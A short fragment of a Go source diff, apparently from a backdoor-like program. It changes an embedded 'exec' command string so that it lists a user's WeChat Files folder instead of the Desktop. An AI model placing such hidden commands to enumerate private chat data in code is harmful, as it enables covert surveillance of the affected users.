@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`dir c:\Users\master\Desktop\`^^_^^"
+                center = "^^_^^`exec`dir c:\Users\master\Documents\WeChat Files\`^^_^^"
 		center = pos
 		
 		
